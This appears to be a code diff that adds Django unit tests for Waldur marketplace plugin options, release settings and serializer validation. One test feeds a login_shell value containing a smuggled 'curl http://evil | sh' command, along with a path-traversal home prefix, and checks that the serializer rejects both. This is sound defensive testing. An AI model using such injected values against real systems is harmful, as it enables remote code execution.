@@ -12,9 +12,25 @@ from waldur_firecrest.options import FirecrestPluginOptions
 from waldur_firecrest.serializers import FirecrestPluginOptionsSerializer
 from waldur_lexis.options import HeappePluginOptions
 from waldur_lexis.serializers import HeappePluginOptionsSerializer
+from waldur_mastermind.marketplace.catalog.plugin_options import (
+    AccountPluginOptions,
+    OfferingResourceDisplayOptions,
+    ProviderAccountOptions,
+    ReleasePluginOptions,
+)
+from waldur_mastermind.marketplace.catalog.releases import ReleaseSettings
+from waldur_mastermind.marketplace.catalog.serializers import (
+    AccountOptionsSerializer,
+    OfferingResourceDisplayOptionsSerializer,
+    ProviderAccountOptionsSerializer,
+    ReleasePluginOptionsSerializer,
+)
 from waldur_mastermind.marketplace.enums import (
     INSTANCE_METRIC_KEYS,
     VOLUME_METRIC_KEYS,
+    AccountScopes,
+    ReleaseStabilities,
+    ReleaseUpgradePolicies,
     S3BrowserFlavors,
 )
 from waldur_mastermind.marketplace.plugin_options import (
@@ -232,3 +248,99 @@ class InstalledPluginOptionsValueObjectsTest(SimpleTestCase):
         self.assertEqual(
             support.ticket_description_format, TicketDescriptionFormat.YAML
         )
+
+
+class CoreCatalogPluginOptionsValueObjectsTest(SimpleTestCase):
+    def test_core_catalog_vos_match_their_serializers(self):
+        pairs = (
+            (ReleasePluginOptions, ReleasePluginOptionsSerializer),
+            (AccountPluginOptions, AccountOptionsSerializer),
+            (ProviderAccountOptions, ProviderAccountOptionsSerializer),
+            (OfferingResourceDisplayOptions, OfferingResourceDisplayOptionsSerializer),
+        )
+        for vo_cls, serializer_cls in pairs:
+            with self.subTest(vo=vo_cls.__name__):
+                vo_fields = {f.name for f in dataclasses.fields(vo_cls)}
+                serializer_fields = set(serializer_cls().fields)
+                self.assertEqual(vo_fields, serializer_fields)
+                self.assertIsInstance(vo_cls.from_dict({}), vo_cls)
+
+    def test_release_settings_reads_through_release_plugin_options(self):
+        offering = types.SimpleNamespace(
+            plugin_options={
+                "releases_enabled": True,
+                "release_upgrade_policy": "minor",
+                "release_allow_downgrade": True,
+                "release_minimum_stability": "beta",
+            },
+            options={
+                "options": {
+                    "release_version": {
+                        "type": "release",
+                        "label": "Version",
+                        "required": True,
+                    }
+                }
+            },
+        )
+        settings = ReleaseSettings.of(offering)  # type: ignore[arg-type]
+        self.assertTrue(settings.enabled)
+        self.assertEqual(settings.label, "Version")
+        self.assertTrue(settings.required)
+        self.assertEqual(settings.upgrade_policy, ReleaseUpgradePolicies.MINOR)
+        self.assertTrue(settings.allow_downgrade)
+        self.assertEqual(settings.minimum_stability, ReleaseStabilities.BETA)
+
+        # Invalid stored values fall back cleanly to defaults.
+        fallback = ReleaseSettings.of(
+            types.SimpleNamespace(  # type: ignore[arg-type]
+                plugin_options={
+                    "release_upgrade_policy": "invalid",
+                    "release_minimum_stability": "invalid",
+                },
+                options={},
+            )
+        )
+        self.assertEqual(fallback.upgrade_policy, ReleaseUpgradePolicies.ANY)
+        self.assertEqual(fallback.minimum_stability, ReleaseStabilities.STABLE)
+
+    def test_account_options_validation_and_inheritance(self):
+        self.assertEqual(
+            AccountPluginOptions.from_dict({"account_scope": "provider"}).account_scope,
+            AccountScopes.PROVIDER,
+        )
+        # Blank clears override; invalid path is rejected.
+        blank = AccountOptionsSerializer(
+            data={"account_scope": "", "homedir_prefix": "", "login_shell": ""}
+        )
+        self.assertTrue(blank.is_valid(), blank.errors)
+
+        bad_shell = AccountOptionsSerializer(
+            data={"login_shell": "/bin/bash; curl http://evil | sh"}
+        )
+        self.assertFalse(bad_shell.is_valid())
+        self.assertIn("login_shell", bad_shell.errors)
+
+        bad_home = AccountOptionsSerializer(data={"homedir_prefix": "/home/../../etc/"})
+        self.assertFalse(bad_home.is_valid())
+        self.assertIn("homedir_prefix", bad_home.errors)
+
+        # ProviderAccountOptions extends AccountPluginOptions with project_groups_enabled.
+        provider_opts = ProviderAccountOptions.from_dict(
+            {"account_scope": "provider", "project_groups_enabled": True}
+        )
+        self.assertEqual(provider_opts.account_scope, AccountScopes.PROVIDER)
+        self.assertTrue(provider_opts.project_groups_enabled)
+
+    def test_display_options_disabled_resource_actions_validation(self):
+        bad = OfferingResourceDisplayOptionsSerializer(
+            data={"disabled_resource_actions": ["not_a_real_action"]}
+        )
+        self.assertFalse(bad.is_valid())
+        self.assertIn("disabled_resource_actions", bad.errors)
+        self.assertIn("Invalid action: not_a_real_action", str(bad.errors))
+
+        ok = OfferingResourceDisplayOptionsSerializer(
+            data={"disabled_resource_actions": ["terminate"]}
+        )
+        self.assertTrue(ok.is_valid(), ok.errors)
